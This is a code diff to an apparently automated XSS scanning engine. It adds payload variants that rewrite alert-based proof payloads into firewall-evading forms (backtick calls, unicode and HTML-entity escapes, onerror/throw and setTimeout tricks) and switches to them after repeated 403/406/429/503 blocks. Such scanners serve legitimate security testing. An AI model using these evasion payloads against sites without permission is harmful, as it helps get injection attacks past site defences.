@@ -9,7 +9,7 @@ import threading
 import time
 from urllib.parse import parse_qsl, quote, urlencode, urlsplit, urlunsplit
 
-from . import domtaint, memguard, params, rcache, runlog
+from . import adapt, domtaint, memguard, params, rcache, runlog
 
 _MARK_CALL_RE = re.compile(
     r"(?:(?<=%[0-9A-Fa-f][0-9A-Fa-f])|\b)(alert|confirm|prompt)\s*"
@@ -17,10 +17,78 @@ _MARK_CALL_RE = re.compile(
     re.IGNORECASE)
 
 
+_CALL_NAME = (r"((?:\\u00[0-9A-Fa-f]{2}|%[0-9A-Fa-f]{2}|(?<=%[0-9A-Fa-f][0-9A-Fa-f])[acp]|\b[acp])"
+              r"(?:lert|onfirm|rompt))")
+_PCT_CALL_RE = re.compile(_CALL_NAME + r"%28.*?%29", re.IGNORECASE)
+_TICK_CALL_RE = re.compile(_CALL_NAME + r"`[^`]*`", re.IGNORECASE)
+_ESC_CALL_RE = re.compile(r"((?:\\u00[0-9A-Fa-f]{2}|&#[0-9]{2,3};)(?:lert|onfirm|rompt))"
+                          r"\((?:[^()]|\([^()]*\))*\)", re.IGNORECASE)
+
+
+_ENT_PAREN_RE = re.compile(r"\b((?:alert|confirm|prompt))&#40;.*?&#41;", re.IGNORECASE)
+_ODD_CALL_RE = re.compile(r"((?:\b(?:alert|confirm|prompt)\?\.)|(?:\((?:alert|confirm|prompt)\)))"
+                          r"\((?:[^()]|\([^()]*\))*\)", re.IGNORECASE)
+_TIMEOUT_CALL_RE = re.compile(r"(setTimeout`(?:alert|confirm|prompt)\\x28).*?(\\x29`)")
+_THROW_CALL_RE = re.compile(r"(onerror=(?:alert|confirm|prompt);throw)\+?[A-Za-z0-9]*")
+
+
+def _styled_variants(p, m):
+    out = []
+    if _TIMEOUT_CALL_RE.search(p):
+        out.append(_TIMEOUT_CALL_RE.sub(
+            lambda mm: mm.group(1) + "/" + m + "/.source" + mm.group(2), p))
+    if _THROW_CALL_RE.search(p):
+        out.append(_THROW_CALL_RE.sub(lambda mm: mm.group(1) + "/" + m + "/.source", p))
+    if _PCT_CALL_RE.search(p):
+        out.append(_PCT_CALL_RE.sub(lambda mm: mm.group(1) + "%28/" + m + "/.source%29", p))
+    if _TICK_CALL_RE.search(p):
+        out.append(_TICK_CALL_RE.sub(lambda mm: mm.group(1) + "`" + m + "`", p))
+    if _ESC_CALL_RE.search(p):
+        out.append(_ESC_CALL_RE.sub(lambda mm: mm.group(1) + "(/" + m + "/.source)", p))
+    if _ENT_PAREN_RE.search(p):
+        out.append(_ENT_PAREN_RE.sub(
+            lambda mm: mm.group(1) + "&#40;/" + m + "/.source&#41;", p))
+    if _ODD_CALL_RE.search(p):
+        out.append(_ODD_CALL_RE.sub(lambda mm: mm.group(1) + "(/" + m + "/.source)", p))
+    return [v for v in out if v != p]
+
+
+WAF_RUN_SWITCH = 5
+
+
+def _bypass_candidates(cands, m, host):
+    call = "alert(/%s/.source)" % m
+    forms = ("alert`%s`" % m,
+             "\\u0061lert(/%s/.source)" % m,
+             "&#97;lert(/%s/.source)" % m,
+             "top.onerror=alert;throw/%s/.source" % m,
+             "setTimeout`alert\\x28/%s/.source\\x29`" % m,
+             "alert%%28/%s/.source%%29" % m)
+    out = []
+    seen = set(cands)
+    for p in [c for c in cands if call in c][:6]:
+        for form in forms:
+            if "%28" in form and not p.lower().lstrip().startswith("javascript:"):
+                continue
+            if form.startswith("&#") and not re.search(r"\bon[a-z]+\s*=", p, re.IGNORECASE):
+                continue
+            v = p.replace(call, form)
+            if v not in seen:
+                seen.add(v)
+                out.append(v)
+    order = sorted(range(len(out)), key=lambda i: (-adapt.score(host, adapt.family(out[i])), i))
+    return [out[i] for i in order][:16]
+
+
 def _marker_variants(working, m):
     out = []
     seen = set()
     repls = ["alert(/%s/.source)" % m, "alert('%s')" % m, SHORT_CALL]
+    for p in working or []:
+        for v in _styled_variants(p, m):
+            if v not in seen:
+                seen.add(v)
+                out.append(v)
     for p in working or []:
         if not _MARK_CALL_RE.search(p):
             continue
@@ -679,11 +747,11 @@ class Engine:
 
     @staticmethod
     def _fired(msgs, marker) -> bool:
-        return any((x or "").strip() == marker for x in msgs)
+        return any((x or "").strip() in (marker, "Uncaught " + marker) for x in msgs)
 
     def _phase_of(self, marker) -> str:
         for k, v in self._phase.items():
-            if (k or "").strip() == marker:
+            if (k or "").strip() in (marker, "Uncaught " + marker):
                 return v
         return "auto"
 
@@ -836,11 +904,26 @@ class Engine:
         fallback = None
         blocked = 0
         tried = 0
-        for payload in cands:
+        run = 0
+        switched = False
+        idx = 0
+        while idx < len(cands):
+            if run >= WAF_RUN_SWITCH and not switched:
+                switched = True
+                try:
+                    host = urlsplit(f.get("url", "")).netloc.lower()
+                except ValueError:
+                    host = ""
+                cands[idx:idx] = _bypass_candidates(cands, m, host)
+            payload = cands[idx]
+            idx += 1
             msgs = self._inject(f, payload)
             tried += 1
             if self._status and self._status[-1] in (403, 406, 429, 503):
                 blocked += 1
+                run += 1
+            else:
+                run = 0
             if self._fired(msgs, m):
                 phase = self._phase_of(m)
                 shot = self._shot
@@ -1484,6 +1567,7 @@ def _pick_pages(pages, per_host):
     out = []
     count = {}
     seen = set()
+    later = []
     for pg in pages or []:
         u = pg.get("url") if isinstance(pg, dict) else pg
         if not u:
@@ -1494,10 +1578,29 @@ def _pick_pages(pages, per_host):
             continue
         seen.add(key)
         h = parts.hostname or ""
+        rec = pg if isinstance(pg, dict) else {"url": u, "params": []}
         if per_host and count.get(h, 0) >= per_host:
+            later.append((h, rec))
             continue
         count[h] = count.get(h, 0) + 1
-        out.append(pg if isinstance(pg, dict) else {"url": u, "params": []})
+        out.append(rec)
+    if not later:
+        return out
+    sigs = {pg.get("sig") for pg in out if pg.get("sig")}
+    extra = {}
+    bonus = max(1, per_host // 2)
+    for want_lead in (True, False):
+        for h, rec in later:
+            sig = rec.get("sig")
+            if not sig or rec in out or extra.get(h, 0) >= bonus:
+                continue
+            if want_lead and not rec.get("lead"):
+                continue
+            if not want_lead and sig in sigs:
+                continue
+            sigs.add(sig)
+            extra[h] = extra.get(h, 0) + 1
+            out.append(rec)
     return out
 
 
